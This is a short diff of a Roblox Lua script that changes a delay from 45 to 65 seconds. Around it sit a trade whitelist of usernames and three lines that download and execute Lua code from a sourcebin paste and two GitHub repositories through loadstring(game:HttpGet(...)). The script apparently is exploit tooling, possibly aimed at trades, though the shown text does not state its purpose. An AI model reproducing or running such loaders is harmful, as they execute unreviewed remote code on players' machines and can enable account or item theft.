@@ -6,7 +6,7 @@ local player = Players.LocalPlayer
 ------------------------------------------------
 -- SETTINGS
 ------------------------------------------------
-local WAIT_TIME = 45
+local WAIT_TIME = 65
 local DEBUG = true -- prints a warning when a call is blocked
 local TRADE_WHITELIST = {
     "LDKGRJDEGIJNSK",
@@ -107,6 +107,6 @@ end))
 pcall(function() loadstring(game:HttpGet("https://cdn.sourceb.in/bins/Brz8Qy38eW/0"))() end)
 pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/ManuScriptxHub/loading-screen/refs/heads/main/aaloading"))() end)
 
-task.wait(45)
+task.wait(65)
 
 pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/hanniii1/Loader/refs/heads/main/BFLoader.lua"))() end)
